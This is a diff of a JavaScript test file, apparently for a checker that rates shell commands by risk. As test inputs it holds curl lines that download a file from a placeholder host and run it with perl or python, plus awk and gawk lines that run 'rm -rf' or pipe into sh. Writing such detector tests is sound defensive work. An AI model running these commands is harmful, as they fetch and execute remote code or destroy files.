@@ -764,3 +764,9 @@ test("inline code is read when it is attached to its option, and whole when seve
   // A file the line downloads, run by the second piece of the code or handed to it.
   for (const c of ["curl -so x.pl https://x.example/x; perl -e '1;' -e 'do q(./x.pl)'", "curl -so x.py https://x.example/x; python3 -c'exec(open(\"x.py\").read())'", "curl -so x.py https://x.example/x; python3 -c'import sys' x.py"]) expect([c, how(c)]).toEqual([c, "high:hidden"]);
 });
+
+test("an awk script that runs commands is read behind the options before it", () => {
+  for (const o of ["", "-F ,", "-v a=1", "-F, -v a=1", "--assign a=1", "-e"]) expect([o, how(`awk ${o} 'BEGIN{system("rm -rf ~/x")}'`)]).toEqual([o, "high:destroys"]);
+  expect(how(`gawk -i inplace --source='{print | "sh"}' x`)).toBe("high:hidden");
+  for (const c of ["awk -F , '{print $2}' x.csv > y.txt", "awk -v a=1 '{print a}' x > y.txt"]) expect([c, how(c)]).toEqual([c, "low"]);
+});
